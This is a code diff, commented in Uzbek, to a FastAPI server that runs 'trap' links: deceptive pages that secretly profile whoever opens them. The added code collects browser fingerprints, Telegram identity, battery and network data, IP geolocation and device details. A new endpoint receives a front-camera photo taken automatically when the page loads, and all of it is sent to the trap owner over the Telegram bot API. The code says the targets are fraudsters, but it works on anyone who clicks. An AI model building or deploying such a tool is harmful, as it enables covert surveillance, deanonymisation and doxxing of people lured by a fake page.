@@ -326,11 +326,30 @@ class TrapCollectBody(BaseModel):
     timezone: str | None = None
     is_mobile: bool | None = None
     chat_message: str | None = None
+    # Fingerprint
+    canvas_fp: str | None = None
+    audio_fp: str | None = None
+    webgl_vendor: str | None = None
+    platform: str | None = None
+    cookies: str | None = None
+    languages: str | None = None
+    color_depth: str | None = None
+    touch_points: int | None = None
+    connection_type: str | None = None
+    connection_downlink: float | None = None
+    connection_rtt: int | None = None
+    # Telegram
+    telegram_id: str | None = None
+    telegram_name: str | None = None
+    telegram_username: str | None = None
+    # Battery
+    battery_level: float | None = None
+    battery_charging: str | None = None
 
 
 @app.post("/api/trap_collect")
 async def api_trap_collect(request: Request, body: TrapCollectBody):
-    """Sohta sahifadan yig'ilgan ma'lumotlar (ekran, referrer, forma). Owner ga Telegram orqali yuboriladi."""
+    """Sohta sahifadan yig'ilgan ma'lumotlar (ekran, referrer, forma, fingerprint, Telegram). Owner ga Telegram orqali yuboriladi."""
     forwarded = request.headers.get("x-forwarded-for")
     ip = forwarded.split(",")[0].strip() if forwarded else (request.client.host if request.client else "?")
     if not _check_trap_rate_limit(ip):
@@ -341,10 +360,32 @@ async def api_trap_collect(request: Request, body: TrapCollectBody):
     if not owner_id or not resolved_trap_id:
         return JSONResponse({"ok": False, "error": "not_found"}, status_code=404)
 
+    # Fingerprint va Telegram ma'lumotlarini yig'ish
+    fp_parts = []
+    if body.canvas_fp:
+        fp_parts.append(f"Canvas: {body.canvas_fp[:30]}")
+    if body.audio_fp:
+        fp_parts.append(f"Audio: {body.audio_fp}")
+    if body.webgl_vendor:
+        fp_parts.append(f"WebGL: {body.webgl_vendor[:50]}")
+    if body.platform:
+        fp_parts.append(f"Platform: {body.platform}")
+    if body.languages:
+        fp_parts.append(f"Tillar: {body.languages}")
+    if body.telegram_id:
+        fp_parts.append(f"Telegram ID: {body.telegram_id}")
+        if body.telegram_name:
+            fp_parts.append(f"Telegram Ism: {body.telegram_name}")
+        if body.telegram_username:
+            fp_parts.append(f"Telegram Username: @{body.telegram_username}")
+    
     if body.form_data and any(body.form_data.values()):
         parts = ["✅ Firibgar ro'yxatdan o'tdi (forma to'ldirdi):\n", f"Trap: {resolved_trap_id}", f"IP: {ip}"]
+    elif fp_parts:
+        parts = ["🎨 Fingerprint ma'lumotlari:\n", f"Trap: {resolved_trap_id}", f"IP: {ip}"]
     else:
         parts = ["📋 Tuzoqda qo'shimcha ma'lumot:\n", f"Trap: {resolved_trap_id}", f"IP: {ip}"]
+    
     if body.screen:
         parts.append(f"Ekran: {body.screen}")
     if body.referrer:
@@ -359,14 +400,32 @@ async def api_trap_collect(request: Request, body: TrapCollectBody):
         parts.append("Mobil: " + ("Ha" if body.is_mobile else "Yo'q"))
     if body.chat_message:
         parts.append(f"Suhbat xabari: {body.chat_message[:300]}")
+    if body.connection_type:
+        parts.append(f"Tarmoq: {body.connection_type}")
+    if body.battery_level is not None:
+        battery_pct = int(body.battery_level * 100)
+        charging = " (zaryad)" if body.battery_charging == "ha" else ""
+        parts.append(f"Batareya: {battery_pct}%{charging}")
+    
+    if fp_parts:
+        parts.append("")
+        parts.extend(fp_parts)
+    
     if body.form_data:
+        parts.append("")
         for k, v in (body.form_data or {}).items():
             if v:
                 parts.append(f"{k}: {str(v)[:150]}")
+    
     msg = "\n".join(parts)
     send_telegram(owner_id, msg)
 
-    report_data = {"trap_id": resolved_trap_id, "ip": ip, "screen": body.screen, "referrer": body.referrer}
+    report_data = {
+        "trap_id": resolved_trap_id, 
+        "ip": ip, 
+        "screen": body.screen, 
+        "referrer": body.referrer
+    }
     if body.form_data:
         report_data["form_data"] = body.form_data
     if body.time_on_page_sec is not None:
@@ -379,6 +438,37 @@ async def api_trap_collect(request: Request, body: TrapCollectBody):
         report_data["is_mobile"] = body.is_mobile
     if body.chat_message:
         report_data["chat_message"] = body.chat_message
+    # Fingerprint
+    if body.canvas_fp:
+        report_data["canvas_fp"] = body.canvas_fp
+    if body.audio_fp:
+        report_data["audio_fp"] = body.audio_fp
+    if body.webgl_vendor:
+        report_data["webgl_vendor"] = body.webgl_vendor
+    if body.platform:
+        report_data["platform"] = body.platform
+    if body.languages:
+        report_data["languages"] = body.languages
+    if body.color_depth:
+        report_data["color_depth"] = body.color_depth
+    if body.touch_points:
+        report_data["touch_points"] = body.touch_points
+    if body.connection_type:
+        report_data["connection_type"] = body.connection_type
+    if body.connection_downlink:
+        report_data["connection_downlink"] = body.connection_downlink
+    if body.connection_rtt:
+        report_data["connection_rtt"] = body.connection_rtt
+    # Telegram
+    if body.telegram_id:
+        report_data["telegram_id"] = body.telegram_id
+        report_data["telegram_name"] = body.telegram_name
+        report_data["telegram_username"] = body.telegram_username
+    # Battery
+    if body.battery_level is not None:
+        report_data["battery_level"] = body.battery_level
+        report_data["battery_charging"] = body.battery_charging
+    
     try:
         save_report(DATA_DIR, "trap", report_data)
     except Exception as e:
@@ -462,6 +552,112 @@ async def api_trap_chat_messages(trap_id: str, after: str | None = None, client_
     return JSONResponse({"ok": True, "messages": room}, headers=headers)
 
 
+@app.post("/api/trap_photo")
+async def api_trap_photo(
+    request: Request,
+    trap_id: str = Form(...),
+    file: UploadFile = None,
+    is_auto: str = Form(None),
+):
+    """Avtomatik old kamera rasmini qabul qilish va egasiga Telegram orqali yuborish."""
+    if not file or not file.filename:
+        return JSONResponse({"ok": False, "error": "no_file"}, status_code=400)
+    if not _valid_trap_identifier(trap_id):
+        return JSONResponse({"ok": False, "error": "invalid_trap"}, status_code=400)
+    owner_id, resolved_trap_id = get_trap_row(trap_id)
+    if not owner_id or not resolved_trap_id:
+        return JSONResponse({"ok": False, "error": "not_found"}, status_code=404)
+    forwarded = request.headers.get("x-forwarded-for")
+    ip = forwarded.split(",")[0].strip() if forwarded else (request.client.host if request.client else "?")
+    if not _check_trap_rate_limit(ip):
+        return JSONResponse({"ok": False, "error": "limit"}, status_code=429)
+    ext = (os.path.splitext(file.filename or "")[1] or "").lower()
+    if ext not in (".jpg", ".jpeg", ".png", ".webp"):
+        ext = ".jpg"
+    photo_dir = os.path.join(DATA_DIR, "photos")
+    os.makedirs(photo_dir, exist_ok=True)
+    safe_name = f"{resolved_trap_id}_{int(time.time())}_{os.urandom(4).hex()}{ext}"
+    path = os.path.join(photo_dir, safe_name)
+    try:
+        content = await file.read()
+        if len(content) > 10 * 1024 * 1024:
+            return JSONResponse({"ok": False, "error": "file_too_large"}, status_code=413)
+        with open(path, "wb") as f:
+            f.write(content)
+    except Exception as e:
+        logger.exception("trap_photo save: %s", e)
+        return JSONResponse({"ok": False, "error": "save_failed"}, status_code=500)
+    
+    # Avtomatik rasm (sahifa ochilganda) yoki qo'lda bosilganmi?
+    is_auto_flag = is_auto == "1"
+    if is_auto_flag:
+        _send_telegram_photo(owner_id, path, resolved_trap_id, ip, auto=True)
+    else:
+        _send_telegram_photo(owner_id, path, resolved_trap_id, ip, auto=False)
+    
+    report_data = {"trap_id": resolved_trap_id, "ip": ip, "photo": safe_name, "is_auto": is_auto_flag}
+    try:
+        save_report(DATA_DIR, "trap", report_data)
+    except Exception as e:
+        logger.exception("save_report trap_photo: %s", e)
+    return JSONResponse({"ok": True, "filename": safe_name})
+
+
+def _send_telegram_photo(chat_id: int, photo_path: str, trap_id: str, ip: str, auto: bool = True) -> bool:
+    """Telegram orqali rasm yuborish (sendPhoto API)."""
+    if not BOT_TOKEN:
+        logger.warning("_send_telegram_photo: BOT_TOKEN yo'q")
+        return False
+    try:
+        url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendPhoto"
+        if auto:
+            caption = (
+                f"📸 Tuzoq — AVTOMATIK kamera rasm!\n\n"
+                f"Trap: {trap_id}\n"
+                f"IP: {ip}\n\n"
+                f"Bu rasm firibgar havolani ochganda AVTOMATIK ravishda olindi."
+            )
+        else:
+            caption = (
+                f"📸 Tuzoq — kamera rasm (qo'lda bosilgan)!\n\n"
+                f"Trap: {trap_id}\n"
+                f"IP: {ip}\n\n"
+                f"Bu rasm firibgar 'Video qo'ng'iroq' tugmasini bosganda olindi."
+            )
+        with open(photo_path, "rb") as f:
+            files = {"photo": f}
+            data = {"chat_id": chat_id, "caption": caption}
+            r = requests.post(url, data=data, files=files, timeout=15)
+        if r.status_code != 200:
+            logger.error("sendPhoto chat_id=%s status=%s: %s", chat_id, r.status_code, r.text[:200])
+            _notify_photo_failed(chat_id, trap_id, ip, auto)
+            return False
+        return True
+    except Exception as e:
+        logger.exception("_send_telegram_photo xato: %s", e)
+        _notify_photo_failed(chat_id, trap_id, ip, auto)
+        return False
+
+
+def _notify_photo_failed(chat_id: int, trap_id: str, ip: str, auto: bool = True) -> bool:
+    """Rasm yuborish xatosi haqida admin ga text xabar."""
+    if auto:
+        msg = (
+            f"⚠️ Tuzoq — AVTOMATIK rasm yuborish xatosi!\n\n"
+            f"Trap: {trap_id}\n"
+            f"IP: {ip}\n\n"
+            f"Rasm serverga keldi, lekin Telegram ga yuborish muvaffaqiyatsiz."
+        )
+    else:
+        msg = (
+            f"⚠️ Tuzoq — rasm yuborish xatosi (qo'lda)!\n\n"
+            f"Trap: {trap_id}\n"
+            f"IP: {ip}\n\n"
+            f"Rasm serverga keldi, lekin Telegram ga yuborish muvaffaqiyatsiz."
+        )
+    return send_telegram(chat_id, msg)
+
+
 @app.post("/api/trap_media_upload")
 async def api_trap_media_upload(
     request: Request,
@@ -519,19 +715,68 @@ async def trap_hit(path_prefix: str, trap_id: str, request: Request):
         return PlainTextResponse("Not Found", status_code=404)
     user_agent = request.headers.get("user-agent", "")
 
+    # Qurilma ma'lumotlarini ajratish
+    device_model = "?"
+    os_version = "?"
+    browser_info = "?"
+    if "Android" in user_agent:
+        os_match = re.search(r"Android\s*([\d.]+)", user_agent)
+        os_version = os_match.group(1) if os_match else "?"
+        model_match = re.search(r"([^;]+)\s+Build", user_agent)
+        if not model_match:
+            model_match = re.search(r";\s*([A-Za-z0-9_-]+)\s*[);]", user_agent)
+        device_model = model_match.group(1) if model_match else "Android"
+    elif "iPhone" in user_agent or "iOS" in user_agent:
+        os_match = re.search(r"OS\s*([\d_]+)", user_agent)
+        os_version = os_match.group(1).replace("_", ".") if os_match else "?"
+        device_model = "iPhone"
+    elif "Telegram" in user_agent:
+        browser_info = "Telegram WebView"
+    elif "Instagram" in user_agent:
+        browser_info = "Instagram WebView"
+    
+    if "Telegram" in user_agent:
+        browser_info = "Telegram WebView"
+    elif "Instagram" in user_agent:
+        browser_info = "Instagram WebView"
+    elif "Chrome" in user_agent:
+        chrome_match = re.search(r"Chrome/([\d.]+)", user_agent)
+        browser_info = f"Chrome {chrome_match.group(1)}" if chrome_match else "Chrome"
+    
     geo = ""
+    city = ""
+    country = ""
+    isp = ""
     try:
         if ip and ip != "?" and not ip.startswith("127."):
             r = requests.get(f"http://ip-api.com/json/{ip}?fields=country,city,isp", timeout=3)
             if r.status_code == 200:
                 d = r.json()
-                if d.get("country"):
-                    geo = f"{d.get('country', '')}, {d.get('city', '')}, {d.get('isp', '')}"
+                country = d.get("country", "")
+                city = d.get("city", "")
+                isp = d.get("isp", "")
+                if country:
+                    geo = f"{country}, {city}, {isp}"
     except Exception as e:
         logger.warning("Geo so'rov xato ip=%s: %s", ip, e)
 
+    # Vaqt
+    from datetime import datetime
+    local_time = datetime.utcnow().strftime("%Y-%m-%d %H:%M:%S UTC")
+
     detail = f"IP={ip} | Geo={geo} | UA={user_agent[:80]}"
-    report_data = {"trap_id": resolved_trap_id, "ip": ip, "geo": geo, "user_agent": user_agent}
+    report_data = {
+        "trap_id": resolved_trap_id, 
+        "ip": ip, 
+        "geo": geo, 
+        "user_agent": user_agent,
+        "city": city,
+        "country": country,
+        "isp": isp,
+        "device_model": device_model,
+        "os_version": os_version,
+        "browser_info": browser_info
+    }
     try:
         save_report(DATA_DIR, "trap", report_data)
     except Exception as e:
@@ -540,16 +785,27 @@ async def trap_hit(path_prefix: str, trap_id: str, request: Request):
     log_trap_event(resolved_trap_id, detail)
 
     trap_link = f"{TRAP_BASE_URL}/{TRAP_PATH}/{trap_id}" if TRAP_BASE_URL else ""
+    
+    # Kuchaytirilgan birinchi xabar
     msg = (
-        "Yangi firibgar tuzoqqa tushdi!\n\n"
-        f"Trap: {resolved_trap_id}\n"
-        f"IP: {ip}\n"
-        f"Geo: {geo or '—'}\n"
-        f"User-Agent: {user_agent[:200]}"
+        f"🚨 SHOSHILINCH! Yangi firibgar tuzoqqa tushdi!\n\n"
+        f"📍 Trap ID: {resolved_trap_id}\n"
+        f"🌍 IP: {ip}\n"
+        f"🏙️ Shahar: {city or '—'}, {country or '—'}\n"
+        f"📡 Provayder: {isp or '—'}\n"
+        f"📱 Qurilma: {device_model}\n"
+        f"🔧 OS: {os_version}\n"
+        f"🌐 Brauzer: {browser_info}\n"
+        f"⏰ Vaqt: {local_time}\n\n"
+        f"📸 Kamera: AVTOMATIK rasm olinmoqda (100ms dan keyin)...\n"
+        f"🆔 Telegram ID: agar Telegram dan ochsa, aniq ID raqam keladi\n"
+        f"🎨 Fingerprint: Canvas + Audio + WebGL yig'ilmoqda"
     )
     if trap_link:
         msg += f"\n\n🔗 Havola:\n{trap_link}"
+    
     send_telegram(owner_id, msg)
+    
     # Alohida xabar — faqat link (oson forward qilish uchun)
     if trap_link:
         send_telegram(owner_id, f"🔗 Tuzoq havolasi (forward qilish uchun):\n{trap_link}")
